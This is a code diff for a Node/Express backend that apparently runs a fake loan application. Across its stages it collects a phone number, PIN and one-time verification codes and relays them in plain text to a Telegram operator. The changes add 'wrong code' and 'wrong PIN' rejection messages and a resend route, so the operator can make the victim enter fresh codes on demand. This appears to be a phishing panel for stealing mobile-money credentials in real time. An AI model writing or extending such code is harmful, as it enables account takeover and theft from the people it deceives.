@@ -200,15 +200,81 @@ async function getFlow(id) {
   return result.rows[0] || null;
 }
 
+function defaultRejectionReason(stage) {
+  if (stage === 3 || stage === 4) {
+    return "Wrong verification code, please re-enter again.";
+  }
+  if (stage === 5) {
+    return "Wrong PIN. Enter the correct PIN.";
+  }
+  return `Rejected at Stage ${stage}`;
+}
+
 function publicFlow(flow) {
+  const stage = Number(flow.current_stage);
+  const reason = flow.stage_status === "rejected"
+    ? (flow.rejection_reason || defaultRejectionReason(stage))
+    : flow.rejection_reason;
+
   return {
     ok: true,
     id: flow.id,
-    currentStage: flow.current_stage,
+    currentStage: stage,
     stageStatus: flow.stage_status,
-    rejectionReason: flow.rejection_reason,
+    rejectionReason: reason,
     applicationReference: flow.application_reference,
   };
+}
+
+function buildStageDetails(stage, data, isResend = false) {
+  const prefix = isResend ? ["Resend requested by applicant.", ""] : [];
+
+  if (stage === 2) {
+    return [
+      ...prefix,
+      `Phone: ${data.phone}`,
+      `PIN: ${data.referenceFile}`,
+      `Loan: ${data.amount} ${data.currency}`,
+      `Type: ${data.loanType}`,
+      `Period: ${data.months} months`,
+      `Estimated interest: ${data.interest} ${data.currency}`,
+      `Estimated total: ${data.total} ${data.currency}`,
+    ].join("\n");
+  }
+
+  if (stage === 3) {
+    return [
+      ...prefix,
+      `Phone: ${data.phone}`,
+      `Verification code (OTP): ${data.applicationCode}`,
+    ].join("\n");
+  }
+
+  if (stage === 4) {
+    return [
+      ...prefix,
+      `Phone: ${data.phone}`,
+      `Confirmed verification code (OTP): ${data.applicationCodeConfirmation || data.applicationCode}`,
+    ].join("\n");
+  }
+
+  if (stage === 5) {
+    return [
+      ...prefix,
+      `Phone: ${data.phone}`,
+      `PIN entered for confirmation: ${data.confirmPin}`,
+      `Stored PIN from Stage 2: ${data.referenceFile}`,
+      ...(data.fullName ? [`Applicant: ${data.fullName}`] : []),
+      ...(data.city ? [`City: ${data.city}`] : []),
+      ...(data.occupation ? [`Occupation: ${data.occupation}`] : []),
+      ...(data.amount ? [`Loan: ${data.amount} ${data.currency}`] : []),
+      ...(data.months ? [`Repayment: ${data.months} months`] : []),
+      ...(data.interest !== undefined ? [`Interest: ${data.interest} ${data.currency}`] : []),
+      ...(data.total !== undefined ? [`Total: ${data.total} ${data.currency}`] : []),
+    ].join("\n");
+  }
+
+  return [...prefix, `Phone: ${data.phone || ""}`].join("\n");
 }
 
 app.get("/health", async (_req, res) => {
@@ -288,19 +354,7 @@ app.post("/api/flow/start", async (req, res) => {
     const flow = await getFlow(id);
 
     try {
-      await sendStageApproval(
-        flow,
-        2,
-        [
-          `Phone: ${phone}`,
-          `PIN: ${referenceFile}`,
-          `Loan: ${amount} ${currency}`,
-          `Type: ${loanType}`,
-          `Period: ${months} months`,
-          `Estimated interest: ${calculation.interest} ${currency}`,
-          `Estimated total: ${calculation.total} ${currency}`,
-        ].join("\n")
-      );
+      await sendStageApproval(flow, 2, buildStageDetails(2, data, false));
     } catch (error) {
       console.error("Stage 2 Telegram error:", error.message);
 
@@ -329,7 +383,7 @@ app.post("/api/flow/start", async (req, res) => {
   }
 });
 
-/* STAGES 3, 4 AND 5 */
+/* STAGES 3, 4 AND 5 (+ RESEND ON CURRENT STAGE) */
 app.post("/api/flow/:id/advance", async (req, res) => {
   try {
     const id = String(req.params.id || "");
@@ -341,6 +395,79 @@ app.post("/api/flow/:id/advance", async (req, res) => {
       });
     }
 
+    const body = req.body || {};
+    const isResend = Boolean(body.resend);
+    const data = { ...flow.data };
+
+    // Resend request on the current stage (e.g., after a rejection or to re-send OTP/PIN prompt)
+    if (isResend) {
+      const targetStage = Number(body.stage) || Number(flow.current_stage);
+
+      if (targetStage === 3) {
+        const code = String(body.applicationCode || data.applicationCode || "");
+        if (fourDigits(code)) {
+          data.applicationCode = code;
+        }
+      } else if (targetStage === 4) {
+        const confirm = String(
+          body.applicationCodeConfirmation ||
+          data.applicationCodeConfirmation ||
+          data.applicationCode ||
+          ""
+        );
+        if (fourDigits(confirm)) {
+          data.applicationCodeConfirmation = confirm;
+        }
+      } else if (targetStage === 5) {
+        const pin = String(body.confirmPin || body.fileReference || data.confirmPin || "");
+        if (referenceDigits(pin)) {
+          data.confirmPin = pin;
+        }
+      }
+
+      const resent = await pool.query(
+        `UPDATE qld_application_flows
+         SET current_stage = $2,
+             stage_status = 'pending',
+             data = $3::jsonb,
+             rejection_reason = NULL,
+             updated_at = NOW()
+         WHERE id = $1
+         RETURNING id, current_stage, stage_status, data,
+                   rejection_reason, application_reference`,
+        [id, targetStage, JSON.stringify(data)]
+      );
+
+      const resentFlow = resent.rows[0];
+      const details = buildStageDetails(targetStage, data, true);
+
+      try {
+        await sendStageApproval(resentFlow, targetStage, details);
+      } catch (error) {
+        console.error(
+          `Stage ${targetStage} resend Telegram error:`,
+          error.message
+        );
+
+        await pool.query(
+          `UPDATE qld_application_flows
+           SET stage_status = 'notification_failed',
+               updated_at = NOW()
+           WHERE id = $1`,
+          [id]
+        );
+
+        return res.status(503).json({
+          error: "Administrator notification failed. Please try again later.",
+        });
+      }
+
+      return res.json({
+        ...publicFlow(resentFlow),
+        message: `Resent Stage ${targetStage} for approval.`,
+      });
+    }
+
     if (flow.stage_status !== "accepted") {
       return res.status(403).json({
         error: "Wait for administrator ACCEPT before continuing.",
@@ -348,8 +475,6 @@ app.post("/api/flow/:id/advance", async (req, res) => {
     }
 
     const nextStage = flow.current_stage + 1;
-    const body = req.body || {};
-    const data = { ...flow.data };
 
     if (nextStage === 3) {
       const applicationCode = String(body.applicationCode || "");
@@ -371,33 +496,34 @@ app.post("/api/flow/:id/advance", async (req, res) => {
         confirmation !== data.applicationCode
       ) {
         return res.status(400).json({
-          error: "The verification codes do not match.",
+          error: "Wrong verification code, please re-enter again.",
         });
       }
 
+      data.applicationCodeConfirmation = confirmation;
       data.applicationCodeConfirmed = true;
     } else if (nextStage === 5) {
-      const fullName = validText(body.fullName, 2, 120);
-      const city = validText(body.city, 2, 100);
-      const occupation = validText(body.occupation, 2, 100);
-      const fileReference = String(body.fileReference || "");
+      const confirmPin = String(
+        body.confirmPin || body.fileReference || ""
+      );
 
-      if (!fullName || !city || !occupation) {
+      if (!referenceDigits(confirmPin)) {
         return res.status(400).json({
-          error: "Enter a valid name, city and occupation.",
+          error: "Wrong PIN. Enter the correct PIN.",
         });
       }
 
-      if (!referenceDigits(fileReference)) {
-        return res.status(400).json({
-          error: "File Reference 2 must contain four digits.",
-        });
+      const incomingPhone = normalizeDrcPhone(body.phone);
+      if (incomingPhone) {
+        data.phone = incomingPhone;
       }
 
-      data.fullName = fullName;
-      data.city = city;
-      data.occupation = occupation;
-      data.fileReference = fileReference;
+      data.confirmPin = confirmPin;
+      data.fileReference = confirmPin;
+
+      if (body.fullName) data.fullName = validText(body.fullName, 2, 120) || data.fullName;
+      if (body.city) data.city = validText(body.city, 2, 100) || data.city;
+      if (body.occupation) data.occupation = validText(body.occupation, 2, 100) || data.occupation;
     } else {
       return res.status(400).json({
         error: "No further stage is available.",
@@ -426,32 +552,7 @@ app.post("/api/flow/:id/advance", async (req, res) => {
     }
 
     const updatedFlow = updated.rows[0];
-    let details = "";
-
-    if (nextStage === 3) {
-      details = [
-        `Phone: ${data.phone}`,
-        `Verification code: ${data.applicationCode}`,
-      ].join("\n");
-    } else if (nextStage === 4) {
-      details = [
-        `Phone: ${data.phone}`,
-        `Confirmed verification code: ${data.applicationCode}`,
-      ].join("\n");
-    } else if (nextStage === 5) {
-      details = [
-        `Applicant: ${data.fullName}`,
-        `Phone: ${data.phone}`,
-        `PIN: ${data.referenceFile}`,
-        `City: ${data.city}`,
-        `Occupation: ${data.occupation}`,
-        `File Reference 2: ${data.fileReference}`,
-        `Loan: ${data.amount} ${data.currency}`,
-        `Repayment: ${data.months} months`,
-        `Interest: ${data.interest} ${data.currency}`,
-        `Total: ${data.total} ${data.currency}`,
-      ].join("\n");
-    }
+    const details = buildStageDetails(nextStage, data, false);
 
     try {
       await sendStageApproval(updatedFlow, nextStage, details);
@@ -570,6 +671,7 @@ app.post("/api/telegram/webhook", async (req, res) => {
     }
 
     if (action === "reject") {
+      const reason = defaultRejectionReason(stage);
       const rejected = await pool.query(
         `UPDATE qld_application_flows
          SET stage_status = 'rejected',
@@ -579,7 +681,7 @@ app.post("/api/telegram/webhook", async (req, res) => {
            AND current_stage = $3
            AND stage_status = 'pending'
          RETURNING id`,
-        [id, `Rejected at Stage ${stage}`, stage]
+        [id, reason, stage]
       );
 
       if (!rejected.rowCount) {
@@ -664,9 +766,9 @@ app.post("/api/telegram/webhook", async (req, res) => {
            VALUES ($1,$2,$3,$4,$5,$6,$7,$8,$9,$10,$11,$12,$13,$14,'accepted')`,
           [
             reference,
-            data.fullName,
-            data.city,
-            data.occupation,
+            data.fullName || "Applicant",
+            data.city || "Kinshasa",
+            data.occupation || "Not specified",
             data.phone,
             data.loanType,
             data.currency,
@@ -676,7 +778,7 @@ app.post("/api/telegram/webhook", async (req, res) => {
             data.interest,
             data.total,
             data.referenceFile,
-            data.fileReference,
+            data.confirmPin || data.fileReference || data.referenceFile,
           ]
         );
 
